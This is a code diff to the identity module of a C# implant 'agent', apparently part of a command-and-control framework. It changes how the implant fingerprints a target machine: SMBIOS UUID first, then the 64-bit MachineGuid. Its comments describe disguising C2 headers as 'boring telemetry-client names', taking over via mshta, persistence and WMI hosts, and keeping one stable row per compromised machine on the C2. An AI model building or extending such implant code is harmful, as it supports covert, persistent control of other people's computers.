@@ -5,9 +5,10 @@ using System.Runtime.InteropServices;
 namespace CSharpAgent
 {
     // Builds the identity header set (API 1 — X-Device-Id et al., deliberately boring
-    // telemetry-client names) — the SAME contract the JScript agent
-    // ships, so an upgrade takeover keeps ONE stable agent row: the UUID is the same MachineGuid
-    // the JScript agent reads, and every field is derived the same way. The differences from
+    // telemetry-client names) — the SAME contract every breed
+    // ships, so an upgrade takeover keeps ONE stable agent row: the UUID follows the
+    // canonical chain all breeds share (SMBIOS type-1 primary — docs/11 §4.3), and every
+    // field is derived the same way. The differences from
     // the JScript agent are exactly two: X-Client-Id is 2 (this breed) and
     // X-Client-Features carries ONLY the UpgradeNative bit (category 4 → 1000000000000000).
     internal static class Identity
@@ -26,17 +27,16 @@ namespace CSharpAgent
 
         internal static string[][] Build()
         {
-            // CANONICAL machine uuid = the MachineGuid an x86 process sees (the Wow6432Node
-            // copy on a 64-bit host) — that is the only view the JScript breed can reach, so
-            // it is the view every breed must use. MachineGuid IS bitness-visible: HKLM\SOFTWARE
-            // redirects for 32-bit readers, and the two copies hold DIFFERENT GUIDs on many
-            // machines, so a breed that follows its host's bitness (Registry.GetValue / default
-            // view) mints a second agent row on the same target. Chain, identical to the
-            // JScript agent's: 32-bit-view MachineGuid → SMBIOS UUID → omit (nullable — never
-            // a random GUID, never a placeholder; the relay reads a missing header as
-            // identity-less).
-            var guid = MachineGuid32View();
-            if (!LooksLikeGuid(guid)) guid = SmbiosUuid();
+            // CANONICAL machine uuid (docs/11 §4.3 — the chain every breed shares, so one
+            // machine is one agent row regardless of breed): SMBIOS type-1 UUID first (the
+            // exact string Win32_ComputerSystemProduct.UUID returns), then the 64-bit-view
+            // MachineGuid, then omit (nullable — never a random GUID, never a placeholder;
+            // the C2 reads a missing header as identity-less and fills its derived
+            // fallback). SMBIOS first keeps the uuid stable across OS reinstalls and
+            // distinct across hypervisor VM clones; MachineGuid is only the fallback
+            // because firmware tables are absent on some hardware.
+            var guid = SmbiosUuid();
+            if (!LooksLikeGuid(guid)) guid = MachineGuid64View();
             if (!LooksLikeGuid(guid)) guid = "";
 
             var machineArch = MachineArch();
@@ -136,37 +136,52 @@ namespace CSharpAgent
             return true;
         }
 
-        /// <summary>MachineGuid read through the pinned 32-bit registry view — identical to what
-        /// the x86-re-hosted JScript host's RegRead returns, regardless of which bitness hosts
-        /// THIS assembly (x86 mshta takeover vs a 64-bit persistence/WMI host). On a 32-bit OS
-        /// the flag is a no-op (single view). "" when unreadable.</summary>
-        private static string MachineGuid32View()
+        /// <summary>MachineGuid read through the pinned 64-bit registry view — the view
+        /// Windows setup wrote, regardless of which bitness hosts THIS assembly (x86 mshta
+        /// takeover vs a 64-bit persistence/WMI host). The 32-bit view is deliberately
+        /// never requested: Wow6432Node carries no MachineGuid on stock x64 Windows, so a
+        /// 32-bit-view read silently fails and forks the fallback. On a 32-bit OS the
+        /// flag is a no-op (single view). "" when unreadable.</summary>
+        private static string MachineGuid64View()
         {
             try
             {
-                const uint rrfRegSz = 0x02;
-                const uint rrfSubkeyWow6432 = 0x00020000;
+                const uint keyQueryValue = 0x0001;
+                const uint keyWow6464Key = 0x0100;
+                const uint regSz = 2;
                 var hkeyLocalMachine = new IntPtr(0x80000002L); // no sign extension on x64
-                var data = new byte[128];
-                var bytes = (uint)data.Length;
-                uint type;
-                if (NativeImports.RegGetValue(hkeyLocalMachine,
-                        @"SOFTWARE\Microsoft\Cryptography", "MachineGuid",
-                        rrfRegSz | rrfSubkeyWow6432, out type, data, ref bytes) != 0)
+                IntPtr key;
+                if (NativeImports.RegOpenKeyEx(hkeyLocalMachine,
+                        @"SOFTWARE\Microsoft\Cryptography", 0,
+                        keyQueryValue | keyWow6464Key, out key) != 0)
                     return "";
-                var value = System.Text.Encoding.Unicode.GetString(data, 0, (int)bytes);
-                var nul = value.IndexOf('\0');
-                if (nul >= 0) value = value.Substring(0, nul);
-                return value.ToLowerInvariant();
+                try
+                {
+                    var data = new byte[128];
+                    var bytes = (uint)data.Length;
+                    uint type;
+                    if (NativeImports.RegQueryValueEx(key, "MachineGuid", IntPtr.Zero,
+                            out type, data, ref bytes) != 0 || type != regSz)
+                        return "";
+                    var value = System.Text.Encoding.Unicode.GetString(data, 0, (int)bytes);
+                    var nul = value.IndexOf('\0');
+                    if (nul >= 0) value = value.Substring(0, nul);
+                    return value.ToLowerInvariant();
+                }
+                finally
+                {
+                    NativeImports.RegCloseKey(key);
+                }
             }
             catch { }
             return "";
         }
 
-        /// <summary>SMBIOS type-1 System UUID via GetSystemFirmwareTable('RSMB') — byte-for-byte
-        /// the string Win32_ComputerSystemProduct.UUID returns, which is the JScript agent's
-        /// fallback source. No WMI dependency (the fetch-compile ships a single System
-        /// reference). "" when the tables carry no usable type-1 structure.</summary>
+        /// <summary>SMBIOS type-1 System UUID via GetSystemFirmwareTable('RSMB') — the
+        /// CANONICAL machine uuid (docs/11 §4.3), byte-for-byte the string
+        /// Win32_ComputerSystemProduct.UUID returns. No WMI dependency (the fetch-compile
+        /// ships a single System reference). "" when the tables carry no usable type-1
+        /// structure.</summary>
         private static string SmbiosUuid()
         {
             try
@@ -193,7 +208,13 @@ namespace CSharpAgent
                     // structure carrying the full 16 bytes must span at least 0x18 bytes.
                     // Real tables are 0x1B/0x1C long; some omit trailing string-index fields.
                     if (type == 1 && structLength >= 0x18)
-                        return FormatSmbiosUuid(raw, (int)(8 + pos + 8), major, minor);
+                    {
+                        var offset = (int)(8 + pos + 8);
+                        if (UuidPresent(raw, offset))
+                            return FormatSmbiosUuid(raw, offset, major, minor);
+                        // all-0x00 ("not present") / all-0xFF ("not set") = the table has
+                        // no uuid — keep walking (the PIA parser does the same).
+                    }
                     // Skip the formatted area, then the double-NUL-terminated string set.
                     pos += structLength;
                     var nulRun = 0;
@@ -208,6 +229,21 @@ namespace CSharpAgent
             }
             catch { }
             return "";
+        }
+
+        /// <summary>False for the all-0x00 ("not present") and all-0xFF ("not set") SMBIOS
+        /// uuids — both mean the firmware table carries no uuid and the chain must fall
+        /// through instead of emitting a zero/FF guid.</summary>
+        private static bool UuidPresent(byte[] raw, int offset)
+        {
+            var allZero = true;
+            var allFF = true;
+            for (var i = 0; i < 16; i++)
+            {
+                if (raw[offset + i] != 0x00) allZero = false;
+                if (raw[offset + i] != 0xFF) allFF = false;
+            }
+            return !allZero && !allFF;
         }
 
         private static string FormatSmbiosUuid(byte[] raw, int offset, int major, int minor)
